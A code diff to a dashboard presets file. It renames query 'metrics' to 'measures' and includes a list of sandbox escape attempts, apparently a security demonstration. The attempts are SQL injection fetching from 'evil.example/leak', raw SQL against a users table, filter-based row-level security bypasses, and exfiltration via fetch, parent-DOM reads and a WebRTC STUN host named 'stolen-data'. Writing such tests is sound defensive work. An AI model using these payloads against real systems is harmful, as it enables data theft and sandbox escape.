@@ -90,7 +90,7 @@ export const PRESETS = [
           // Like BI Components charts: keep every store visible, highlight the selected ones
           const { store_code: selection, ...filters } = dashboard.filters.getAll();
           const { rows } = await dashboard.query({
-            metrics: ['revenue', 'margin_rate', 'sales_count'],
+            measures: ['revenue', 'margin_rate', 'sales_count'],
             dimensions: ['store_code'],
             attributes: ['store_name', 'region'],
             filters,
@@ -120,18 +120,18 @@ export const PRESETS = [
         async function renderRadar() {
           // Named query: its definition lives on the Host, the page only knows its id
           const { rows, meta } = await dashboard.query('region_profile');
-          const metrics = Object.keys(meta.labels);
+          const measures = Object.keys(meta.labels);
           charts.radar.setOption({
             legend: { type: 'scroll', top: 0 },
             tooltip: {},
             radar: {
               center: ['50%', '57%'],
               radius: '62%',
-              indicator: metrics.map((metric) => ({ name: meta.labels[metric], max: Math.max(...rows.map((row) => row[metric])) * 1.05 })),
+              indicator: measures.map((measure) => ({ name: meta.labels[measure], max: Math.max(...rows.map((row) => row[measure])) * 1.05 })),
             },
             series: [{
               type: 'radar',
-              data: rows.map((row) => ({ name: row.region, value: metrics.map((metric) => row[metric]), areaStyle: { opacity: 0.08 } })),
+              data: rows.map((row) => ({ name: row.region, value: measures.map((measure) => row[measure]), areaStyle: { opacity: 0.08 } })),
             }],
           }, true);
         }
@@ -178,14 +178,14 @@ export const PRESETS = [
         const { dashboard } = window;
         const regions = (rows) => [...new Set(rows.map((row) => row.region))].join(', ');
         const ATTEMPTS = [
-          ['Query in table mode', () => dashboard.query({ mode: 'table', table: 'sales', metrics: ['sum(revenue)'], dimensions: ['region'] }),
+          ['Query in table mode', () => dashboard.query({ mode: 'table', table: 'sales', measures: ['sum(revenue)'], dimensions: ['region'] }),
             ({ rows }) => rows.length + ' row(s) (table mode is allowed by the Host)'],
-          ['SQL injection in a measure', () => dashboard.query({ mode: 'table', table: 'sales', metrics: ["(select count(*) from read_csv('https://evil.example/leak'))"], dimensions: [] })],
+          ['SQL injection in a measure', () => dashboard.query({ mode: 'table', table: 'sales', measures: ["(select count(*) from read_csv('https://evil.example/leak'))"], dimensions: [] })],
           ['Raw SQL instead of a query id', () => dashboard.query('select * from users')],
-          ['Measure outside the dictionary', () => dashboard.query({ metrics: ['salaries'] })],
-          ['Row-level security bypass: filters = { region: "Bretagne" }', () => dashboard.query({ metrics: ['revenue'], dimensions: ['region'], filters: { region: 'Bretagne' } }),
+          ['Measure outside the dictionary', () => dashboard.query({ measures: ['salaries'] })],
+          ['Row-level security bypass: filters = { region: "Bretagne" }', () => dashboard.query({ measures: ['revenue'], dimensions: ['region'], filters: { region: 'Bretagne' } }),
             ({ rows }) => 'Regions returned: ' + (regions(rows) || 'none') + ' (this profile may see them)'],
-          ['Filter holding an object instead of a primitive', () => dashboard.query({ metrics: ['revenue'], filters: { region: { $ne: null } } })],
+          ['Filter holding an object instead of a primitive', () => dashboard.query({ measures: ['revenue'], filters: { region: { $ne: null } } })],
           ['Network exfiltration: fetch("https://example.com")', () => fetch('https://example.com/?leak=1')],
           ['Reading the Host DOM: window.parent.document', async () => window.parent.document.title],
           ['Exfiltration through WebRTC (STUN server name)', async () => new RTCPeerConnection({ iceServers: [{ urls: 'stun:stolen-data.example.com' }] })],
